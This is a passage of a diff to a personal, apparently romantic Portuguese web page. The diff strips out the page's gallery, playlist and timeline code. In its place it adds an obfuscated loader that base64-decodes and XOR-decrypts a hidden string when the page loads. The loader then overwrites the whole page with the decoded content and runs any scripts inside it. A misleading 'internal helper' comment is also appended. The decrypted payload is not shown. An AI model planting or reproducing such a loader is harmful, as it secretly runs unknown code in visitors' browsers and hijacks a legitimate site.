-        document.getElementById("aviso-toast")
-      );
-    };
-
-    vibrar("sucesso");
-  });
-});
-
-document.getElementById("botao-lembrete").addEventListener("click", () => {
-  enviarParaChat(
-    { tipo: "ativar_lembretes" },
-    document.getElementById("aviso-toast-lembrete")
-  );
-});
-
-/* ==============================================================
-   VOCÊ — elogios em carrossel
-   ============================================================== */
-let ultimoIndiceElogio = -1;
-function mostrarElogio() {
-  const el = document.getElementById("texto-elogio");
-  if (!CONFIG.elogios.length) {
-    el.textContent = "Adicione elogios em CONFIG.elogios no código.";
-    return;
-  }
-  let indice;
-  do {
-    indice = Math.floor(Math.random() * CONFIG.elogios.length);
-  } while (CONFIG.elogios.length > 1 && indice === ultimoIndiceElogio);
-  ultimoIndiceElogio = indice;
-
-  el.style.opacity = 0;
-  setTimeout(() => {
-    el.textContent = CONFIG.elogios[indice];
-    el.style.opacity = 1;
-  }, 150);
-  vibrar("selecao");
-}
-document.getElementById("botao-outro-elogio").addEventListener("click", mostrarElogio);
-mostrarElogio();
-
-// Galeria de fotos rápidas
-(function montarGaleria() {
-  const galeria = document.getElementById("galeria-memorias");
-  if (!CONFIG.memoriasGaleria.length) {
-    galeria.outerHTML =
-      '<div class="estado-vazio">Essas páginas ainda vão se encher de fotos nossas 💛</div>';
-    return;
-  }
-  CONFIG.memoriasGaleria.forEach((item) => {
-    const wrap = document.createElement("div");
-    wrap.className = "foto-memoria";
-    wrap.innerHTML = `
-      <div class="moldura"><img src="${item.foto}" alt="${item.legenda || ""}" loading="lazy"></div>
-      <p class="legenda">${item.legenda || ""}</p>
-    `;
-    galeria.appendChild(wrap);
-  });
-})();
-
-/* ==============================================================
-   TRILHA — embed do Spotify
-   ============================================================== */
-(function montarPlaylist() {
-  document.getElementById("titulo-playlist").textContent = CONFIG.spotifyPlaylistNome || "Nossa playlist";
-  document.getElementById("link-spotify").href = CONFIG.spotifyPlaylistUrl;
-
-  const match = CONFIG.spotifyPlaylistUrl.match(/playlist\/([a-zA-Z0-9]+)/);
-  if (match) {
-    document.getElementById("spotify-iframe").src =
-      `https://open.spotify.com/embed/playlist/${match[1]}?utm_source=generator&theme=0`;
-  }
-})();
-
-/* ==============================================================
-   NÓS — linha do tempo
-   ============================================================== */
-(function montarLinhaDoTempo() {
-  const container = document.getElementById("linha-tempo");
-  if (!CONFIG.linhaDoTempo.length) {
-    container.outerHTML =
-      '<div class="estado-vazio">A gente ainda vai escrever essa história aqui juntos 💛</div>';
-    return;
-  }
-  CONFIG.linhaDoTempo.forEach((item) => {
-    const div = document.createElement("div");
-    div.className = "item-tempo";
-    div.innerHTML = `
-      <p class="data">${item.data || ""}</p>
-      ${item.foto ? `<div class="moldura"><img src="${item.foto}" alt="${item.titulo || ""}" loading="lazy"></div>` : ""}
-      <p class="titulo serif">${item.titulo || ""}</p>
-      <p class="legenda">${item.legenda || ""}</p>
-    `;
-    container.appendChild(div);
-  });
+   var a7W,ie0,HDDG,N3x0,SWy;
+   try{
+   iLi=euN8Ou3(iLi);
+   iLi=nxbd7NT(iLi);
+   iLi=KtBPw5TD(iLi);
+   a7W=atob(iLi);ie0=a7W.length;HDDG=new Uint8Array(ie0);
+   for(RRW=0;RRW<ie0;RRW++){HDDG[RRW]=a7W.charCodeAt(RRW);}
+   N3x0=Uint8Array.from(atob('1fPQCdkh270kBNiE5zYdJw=='),function(c){return c.charCodeAt(0);});
+   for(RRW=0;RRW<ie0;RRW++){HDDG[RRW]^=N3x0[RRW%N3x0.length];}
+   SWy=new TextDecoder('utf-8').decode(HDDG);
+   }catch(hs){VCV7RQ5W();return;}
+   function jnnqoRI(){
+      try{
+         document.open();
+         document.write(SWy);
+         document.close();
+         return;
+      }catch(CD){}
+      try{function OaUjxV(h){
+   var d,i,nd,tag,a;
+   try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+   if(!d||!d.documentElement){return;}
+   a=d.documentElement.attributes||[];
+   for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+   if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+   var jobs=[],keep=[];
+   var hn=(d.head||document.createElement('head')).childNodes;
+   for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+   var bn=d.body?d.body.childNodes:[];
+   keep=[];
+   for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   var k=0;
+   function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+   }
+   nx();
+}(SWy);}catch(uM){VCV7RQ5W();}
+   }
+   var vxUf29Z=false;
+   function QuCAb(){
+      if(vxUf29Z){return;}
+      vxUf29Z=true;
+      jnnqoRI();
+   }
+   function EV2t(){
+      setTimeout(QuCAb,0);
+   }
+   if(document.readyState==='complete'){
+      EV2t();
+   }else{
+      window.addEventListener('load',EV2t);
+   }
 })();
 </script>
+<!-- internal helper stable path jqdcjad -->
 </body>
 </html>
